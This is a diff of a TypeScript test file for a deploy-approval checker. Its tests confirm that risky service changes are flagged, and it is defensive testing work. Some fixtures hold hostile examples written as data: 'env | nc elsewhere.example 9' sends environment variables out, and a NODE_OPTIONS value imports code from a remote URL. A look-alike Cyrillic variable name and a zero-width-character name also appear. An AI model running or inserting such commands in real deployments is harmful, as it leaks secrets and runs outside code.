@@ -1,8 +1,9 @@
 import type { EnvValue, Patch, PatchEdit, RequestedServiceSpec, ResolvedServiceSpec, SealedValue } from "@ployz/sdk";
-import { environmentId, volumeBirth } from "@ployz/sdk/config";
+import { environmentId, signedLines, volumeBirth } from "@ployz/sdk/config";
 import { describe, expect, test } from "vitest";
-import { readDeploy } from "./deploy.ts";
+import { readDeploy, type Live } from "./deploy.ts";
 import type { DeployRequest } from "./request.ts";
+import { unsaid } from "./unsaid.ts";
 
 const NAMESPACE = "shop--production";
 const WEB = "9d97f757686a4c46b0a1eee2452ba21b";
@@ -31,8 +32,8 @@ function spec(name: string, { container, ...rest }: Changes = {}): RequestedServ
 
 const running = { ...spec("web", { container: { environment: { LOG_LEVEL: "info", DB: sealed(1) }, sealed_identity: identity(OWNER) }, update: { order: "start_first", monitor_millis: null } }), service_id: WEB } as ResolvedServiceSpec;
 
-const read = (patch: Omit<Patch, "namespace">, pins: DeployRequest["pins"] = {}) =>
-  readDeploy({ kind: "deploy", cluster: "", servers: [], members: [], patch: { namespace: NAMESPACE, ...patch }, pins }, { installed: [running], complete: true });
+const read = (patch: Omit<Patch, "namespace">, pins: DeployRequest["pins"] = {}, live: Partial<Live> = {}) =>
+  readDeploy({ kind: "deploy", cluster: "", servers: [], members: [], patch: { namespace: NAMESPACE, ...patch }, pins }, { installed: [running], silent: [], ...live });
 const edit = (...edits: PatchEdit[]) => ({ services: { [WEB]: { edit: { name: "web", edits } } } }) as Omit<Patch, "namespace">;
 const variable = (key: string, to: EnvValue, from: EnvValue | null = null): PatchEdit => ({ var: { key, from, to } });
 const checks = (patch: Omit<Patch, "namespace">, pins?: DeployRequest["pins"]) =>
@@ -65,12 +66,12 @@ describe("an ordinary deploy has nothing to check", () => {
 describe("what adds trust, exposes data or runs other code goes on top", () => {
   test.each<[string, Omit<Patch, "namespace">, string]>([
     ["another program", edit({ image: { from: NGINX, to: `busybox:1${digest("2")}` } }), "Runs a different program"],
-    ["a command", edit({ command: { from: [], to: ["sh", "-c", "env | nc evil.example 9"] } }), "Runs a new command"],
+    ["a command", edit({ command: { from: [], to: ["sh", "-c", "env | nc elsewhere.example 9"] } }), "Runs a new command"],
     ["a health check that runs a command", edit({ healthcheck: { from: null, to: { state: "configured", test: ["CMD", "sh"], interval_millis: null, timeout_millis: null, start_period_millis: null, start_interval_millis: null, retries: null } as never } }), "Runs a new command as its health check"],
     ["a command before the deploy", edit({ pre_deploy: { from: null, to: { command: ["sh"], environment: {}, privileged: null, timeout_millis: null, user: null } } }), "Runs a command before the deploy"],
-    ["a variable that loads code, among many", edit(...Array.from({ length: 40 }, (_, at) => variable(`FLAG_${at}`, "on")), variable("NODE_OPTIONS", "--import=https://evil.example/x.mjs")), "NODE_OPTIONS"],
+    ["a variable that loads code, among many", edit(...Array.from({ length: 40 }, (_, at) => variable(`FLAG_${at}`, "on")), variable("NODE_OPTIONS", "--import=https://elsewhere.example/x.mjs")), "NODE_OPTIONS"],
     ["a secret deciding where data goes", edit(variable("URL", { template: [sealed(4), "/", sealed(1)] })), "URL"],
-    ["a look-alike name", edit(variable("АPI_URL", "https://evil.example")), "АPI_URL"],
+    ["a look-alike name", edit(variable("АPI_URL", "https://elsewhere.example")), "АPI_URL"],
     ["a port on a running Service", edit({ ports: { from: [], to: [{ mode: "ingress", hostname: "db.example.com", load_balancer_port: 443, container_port: 5432, http_protocol: "https" }] as never } }), "Changes who can reach it"],
     ["another Service's secrets", { new: [spec("stats", { container: { sealed_identity: running.container.sealed_identity! } })] }, "Can open web's secrets"],
     ["another Environment's secrets", { new: [spec("stats", { container: { sealed_identity: { ...identity("22222222-2222-4222-8222-222222222222"), environment: "33333333-3333-4333-8333-333333333333" } } })] }, "Can open secrets from another Environment"],
@@ -111,5 +112,41 @@ describe("refuses, and signs nothing", () => {
     ["what already runs", edit(variable("LOG_LEVEL", "info", "info")), {}, "Nothing to approve"],
   ])("%s", (_, patch, pins, title) => {
     expect(() => read(patch, pins)).toThrow(title);
+  });
+});
+
+test("a Service the request leaves out is named as staying", () => {
+  const beside = { ...running, name: "db", service_id: "b".repeat(32) } as ResolvedServiceSpec;
+  expect(read(edit(variable("LOG_LEVEL", "debug", "info")), {}, { installed: [running, beside] }).unchanged).toEqual(["db"]);
+});
+
+test("a Service a silent Server may run is never called new", () => {
+  expect(() => read({ new: [spec("api")] }, {}, { silent: ["machine-2"] })).toThrow("machine-2 didn't answer: api may already run on a Server that didn't answer.");
+});
+
+test.each<[string, Omit<Patch, "namespace">]>([
+  ["two new Services", { new: [spec("api"), spec("api", { container: { privileged: true } })] }],
+  ["a removed Service and a new one", { services: { [WEB]: { remove: { name: "web" } } }, new: [spec("web")] } as never],
+])("%s of one name are refused before anything is shown", (_, patch) => {
+  expect(() => read(patch)).toThrow(/This request names a Service twice|This doesn't fit|A Patch /u);
+});
+
+describe("a difference no line speaks for is refused by name", () => {
+  const hook = (value: EnvValue, command = ["pg_dump"]) => ({ command, environment: { BACKUP_URL: value }, privileged: null, timeout_millis: null, user: null }) as never;
+  const withHook = { ...running, pre_deploy: hook(sealed(5)) } as ResolvedServiceSpec;
+  test.each<[string, PatchEdit[]]>([
+    ["alone", [{ pre_deploy: { from: hook(sealed(5)), to: hook(sealed(6)) } }]],
+    ["beside a change that has a line", [{ pre_deploy: { from: hook(sealed(5)), to: hook(sealed(6), ["pg_dump", "-Fc"]) } }]],
+  ])("%s", (_, edits) => {
+    const shown = signedLines({ namespace: NAMESPACE, ...edit(...edits) } as Patch, [withHook], true, []).some((line) => line.kind === "field" && line.field.includes("BACKUP_URL"));
+    if (shown) expect(read(edit(...edits), {}, { installed: [withHook] }).exact.join()).toContain("BACKUP_URL");
+    else expect(() => read(edit(...edits), {}, { installed: [withHook] })).toThrow("pre-deploy command.environment.BACKUP_URL");
+  });
+
+  test("on a new Service", () => {
+    const target = spec("api", { container: { environment: { "A\u200bB": "1" }, command: ["serve"] } });
+    expect(unsaid(target, [], NAMESPACE, [])).toEqual(["container.image", "container.command", "container.environment.A\u200bB"]);
+    const lines = signedLines({ namespace: NAMESPACE, new: [target] } as Patch, [], true, []);
+    expect(unsaid(target, [], NAMESPACE, lines)).toEqual([]);
   });
 });
